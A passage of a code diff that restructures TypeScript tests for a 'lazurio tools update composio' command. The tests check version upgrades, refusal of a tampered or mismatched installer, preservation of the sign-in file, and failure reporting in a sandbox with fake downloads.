-      });
-      expect(await update(elsewhere.fetcher)).toMatchObject({
-        kind: "tool-update-failed",
-        tool: "composio",
-        output: "preflight: installation-elsewhere",
-      });
-      expect(elsewhere.requests).toEqual([]);
-    } finally {
-      await box.close();
-    }
-  },
-);
-
-test.skipIf(!posix)(
-  "composio: `lazurio tools update composio` reports the stock version and Lazurio's build after it",
-  async () => {
-    const box = await sandbox();
-    try {
-      const home = join(box.home, ".composio");
-      await mkdir(home, { recursive: true });
-      await mkdir(box.bin, { recursive: true });
-      await writeFile(join(home, "composio"), "#!/bin/sh\necho 0.4.3\n", {
-        mode: 0o755,
-      });
-      await symlink(join(home, "composio"), join(box.bin, "composio"));
-      const source = fakeSource({
-        [composioBuild.installer]: composioInstaller(),
-      });
-      const context = {
-        env: {
-          PATH: box.environment(source.fetcher).path,
-          HOME: box.home,
-        },
+        path: box.environment(fetcher).path,
+        home: box.home,
         platform: "linux",
+        run: runTool,
         install: {
-          fetch: source.fetcher,
+          fetch: fetcher,
           arch: "x64",
           temporaryDirectory: box.home,
         },
-      };
-      const text = await runToolsCommand(["update", "composio"], context);
-      expect(text.code).toBe(0);
-      expect(text.text).toBe("composio: 0.4.3 -> 0.4.3-lazurio.3");
-      const json = await runToolsCommand(
-        ["update", "composio", "--json"],
-        context,
-      );
-      expect(json.code).toBe(0);
-      expect(JSON.parse(json.text)).toMatchObject({
-        kind: "tool-updated",
-        installer: { version: "0.4.3-lazurio.3" },
-        changed: false,
       });
-      // A failed update exits 1 and says why.
-      const failed = await runToolsCommand(["update", "composio"], {
-        ...context,
-        install: { ...context.install, fetch: fakeSource({}).fetcher },
+    const stock = await update();
+    expect(stock).toMatchObject({
+      kind: "tool-updated",
+      tool: "composio",
+      installer: {
+        url: composioBuild.installer,
+        version: "0.4.3-lazurio.3",
+      },
+      changed: true,
+      output: "Installing Composio CLI @composio/cli@0.4.3-lazurio.3",
+    });
+    if (stock.kind !== "tool-updated") throw new Error("not updated");
+    expect(stock.before.version).toBe("0.4.3");
+    expect(stock.after.version).toBe("0.4.3-lazurio.3");
+    expect(stock.after.path).toBe(join(box.bin, "composio"));
+    expect("command" in stock).toBe(false);
+    expect(await readFile(join(home, "user_data.json"), "utf8")).toBe(signIn);
+    // An older build of the fork, the previous pin among them: the same
+    // installer, the pinned build.
+    for (const previous of ["0.4.3-lazurio.1", "0.4.2-lazurio.1"]) {
+      await writeFile(join(home, "composio"), `#!/bin/sh\necho ${previous}\n`, {
+        mode: 0o755,
       });
-      expect(failed.code).toBe(1);
-      expect(failed.text).toBe("composio: update failed\ndownload: http-404");
-    } finally {
-      await box.close();
+      const older = await update();
+      expect(older).toMatchObject({ kind: "tool-updated", changed: true });
+      if (older.kind !== "tool-updated") throw new Error("not updated");
+      expect(older.before.version).toBe(previous);
+      expect(older.after.version).toBe("0.4.3-lazurio.3");
+      expect(await readFile(join(home, "user_data.json"), "utf8")).toBe(signIn);
     }
-  },
-);
+    // An archive that is not the pinned one: the installer refuses it
+    // before it replaces anything, so the working build, its entry and the
+    // sign-in stay byte for byte (Pablo's review of #395).
+    const binaryBefore = await readFile(join(home, "composio"));
+    const linkBefore = await readlink(join(box.bin, "composio"));
+    const tampered = fakeSource({
+      [composioBuild.installer]: composioInstaller(undefined, "0".repeat(64)),
+    });
+    expect(await update(tampered.fetcher)).toMatchObject({
+      kind: "tool-update-failed",
+      tool: "composio",
+      output: expect.stringContaining("installer: exit-1"),
+    });
+    expect(await readFile(join(home, "composio"))).toEqual(binaryBefore);
+    expect(await readlink(join(box.bin, "composio"))).toBe(linkBefore);
+    expect(await readFile(join(home, "user_data.json"), "utf8")).toBe(signIn);
+    // An installer that ignores the pins and ends with another build is no
+    // update: what runs stays and is said as a failure.
+    const other = fakeSource({
+      [composioBuild.installer]: composioInstaller("0.4.4"),
+    });
+    expect(await update(other.fetcher)).toMatchObject({
+      kind: "tool-update-failed",
+      tool: "composio",
+      installer: { version: "0.4.3-lazurio.3" },
+      output:
+        "verify: version-mismatch\nInstalling Composio CLI @composio/cli@0.4.3-lazurio.3",
+    });
+    // A composio elsewhere on PATH stays the operator's: no second copy,
+    // nothing downloaded.
+    await rm(join(box.bin, "composio"));
+    await writeFile(join(box.system, "composio"), "#!/bin/sh\necho 0.4.3\n", {
+      mode: 0o755,
+    });
+    const elsewhere = fakeSource({
+      [composioBuild.installer]: composioInstaller(),
+    });
+    expect(await update(elsewhere.fetcher)).toMatchObject({
+      kind: "tool-update-failed",
+      tool: "composio",
+      output: "preflight: installation-elsewhere",
+    });
+    expect(elsewhere.requests).toEqual([]);
+  } finally {
+    await box.close();
+  }
+});
+
+test("composio: `lazurio tools update composio` reports the stock version and Lazurio's build after it", async () => {
+  const box = await sandbox();
+  try {
+    const home = join(box.home, ".composio");
+    await mkdir(home, { recursive: true });
+    await mkdir(box.bin, { recursive: true });
+    await writeFile(join(home, "composio"), "#!/bin/sh\necho 0.4.3\n", {
+      mode: 0o755,
+    });
+    await symlink(join(home, "composio"), join(box.bin, "composio"));
+    const source = fakeSource({
+      [composioBuild.installer]: composioInstaller(),
+    });
+    const context = {
+      env: {
+        PATH: box.environment(source.fetcher).path,
+        HOME: box.home,
+      },
+      platform: "linux",
+      install: {
+        fetch: source.fetcher,
+        arch: "x64",
+        temporaryDirectory: box.home,
+      },
+    };
+    const text = await runToolsCommand(["update", "composio"], context);
+    expect(text.code).toBe(0);
+    expect(text.text).toBe("composio: 0.4.3 -> 0.4.3-lazurio.3");
+    const json = await runToolsCommand(
+      ["update", "composio", "--json"],
+      context,
+    );
+    expect(json.code).toBe(0);
+    expect(JSON.parse(json.text)).toMatchObject({
+      kind: "tool-updated",
+      installer: { version: "0.4.3-lazurio.3" },
+      changed: false,
+    });
+    // A failed update exits 1 and says why.
+    const failed = await runToolsCommand(["update", "composio"], {
+      ...context,
+      install: { ...context.install, fetch: fakeSource({}).fetcher },
+    });
+    expect(failed.code).toBe(1);
+    expect(failed.text).toBe("composio: update failed\ndownload: http-404");
+  } finally {
+    await box.close();
+  }
+});
